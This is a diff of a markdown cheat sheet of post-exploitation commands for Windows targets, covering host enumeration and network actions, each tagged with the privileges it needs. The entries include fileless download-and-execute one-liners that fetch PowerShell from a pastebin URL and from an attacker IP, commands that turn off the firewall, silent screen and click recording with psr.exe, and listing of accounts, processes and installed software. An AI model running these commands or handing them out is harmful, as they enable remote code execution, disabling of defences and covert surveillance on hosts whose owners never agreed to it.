@@ -16,39 +16,39 @@
 
 ### :octocat: Host-Enumeration
 
-Stop remote process(s) 🔑 **Privileges:** UserLand
+⭕ Stop remote process(s) 🔑 **Privileges:** UserLand
 
     Taskkill /F /IM Python.exe
 
-Basic target host enumeration 🔑 **Privileges:** UserLand
+⭕ Basic target host enumeration 🔑 **Privileges:** UserLand
 
     systeminfo|findstr "Host OS Type"
 
-List Host Schedule Tasks. 🔑 **Privileges:** UserLand
+⭕ List Host Schedule Tasks. 🔑 **Privileges:** UserLand
 
     cmd /R schtasks|findstr "Ready Running"
 
-Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges:** UserLand
+⭕ Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges:** UserLand
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
-List Host Accounts 🔑 **Privileges:** UserLand
+⭕ List Host Accounts 🔑 **Privileges:** UserLand
 
     Get-LocalUser|Select-Object Name,Enabled,Description
 
-List Host Process(s) Running. 🔑 **Privileges:** UserLand
+⭕ List Host Process(s) Running. 🔑 **Privileges:** UserLand
 
     Get-Process|Select-Object Name,Path,Company,Product,StartTime
 
-List Host Groups Available (SID) 🔑 **Privileges:** UserLand
+⭕ List Host Groups Available (SID) 🔑 **Privileges:** UserLand
 
     Get-LocalUser|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon|ft
 
-List Host Applications Installed. 🔑 **Privileges:** UserLand
+⭕ List Host Applications Installed. 🔑 **Privileges:** UserLand
 
     Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* | Select-Object DisplayName, DisplayVersion | Format-Table -AutoSize
 
-Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Privileges:** UserLand
+⭕ Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Privileges:** UserLand
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
 
@@ -58,55 +58,55 @@ Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Priv
 
 ### :octocat: Host-NetWork
 
-Fetch HTML headers 🔑 **Privileges:** UserLand
+⭕ Fetch HTML headers 🔑 **Privileges:** UserLand
 
     curl --head "https://example.com"
 
-List established connections 🔑 **Privileges:** UserLand
+⭕ List established connections 🔑 **Privileges:** UserLand
 
     cmd /c netstat -ano\|findstr "ESTABLISHED"
 
-List firewall rules 🔑 **Privileges:** UserLand
+⭕ List firewall rules 🔑 **Privileges:** UserLand
 
     cmd /c netsh advfirewall show allprofiles
 
-List firewall rules 🔑 **Privileges:** UserLand
+⭕ List firewall rules 🔑 **Privileges:** UserLand
 
     cmd /c netsh advfirewall show currentprofile
 
-start webserver in current directory 🔑 **Privileges:** UserLand
+⭕ Start webserver in current directory 🔑 **Privileges:** UserLand
 
     python -m http.server --bind 192.168.1.72 8080
 
-List contents of a remote directory 🔑 **Privileges:** UserLand
+⭕ List contents of a remote directory 🔑 **Privileges:** UserLand
 
     curl --list-only "https://example.com/foo/"
 
-List SMB shares 🔑 **Privileges:** UserLand
+⭕ List SMB shares 🔑 **Privileges:** UserLand
 
     Get-SmbShare|Select-Object Name,Path,Description
 
-Stop remote firewall 🔑 **Privileges:** Administrator
+⭕ Stop remote firewall 🔑 **Privileges:** Administrator
 
     netsh advfirewall set allprofiles state off
 
-Start remote firewall 🔑 **Privileges:** Administrator
+⭕ Start remote firewall 🔑 **Privileges:** Administrator
 
     netsh advfirewall set allprofiles state on
 
-List Host DNS Entrys 🔑 **Privileges:** UserLand
+⭕ List Host DNS Entrys 🔑 **Privileges:** UserLand
 
     cmd /c ipconfig /displaydns | findstr /C:"Record Name" /C:"A (Host) Record"
 
-Download cmdlet to target machine and exec (FileLess) 🔑 **Privileges:** UserLand
-
+⭕ Download cmdlet to target machine and exec (FileLess) 🔑 **Privileges:** UserLand
+ 
     iex(iwr("http://192.168.1.72/webserver.ps1"))
 
-Download cmdlet to target machine 🔑 **Privileges:** UserLand
+⭕ Download cmdlet to target machine 🔑 **Privileges:** UserLand
 
     iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
 
-Get User Agent 🔑 **Privileges:** UserLand
+⭕ Get User Agent 🔑 **Privileges:** UserLand
 
     Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\internet settings" -Name 'User Agent' -ErrorAction SilentlyContinue|Select-Object 'User Agent'
 
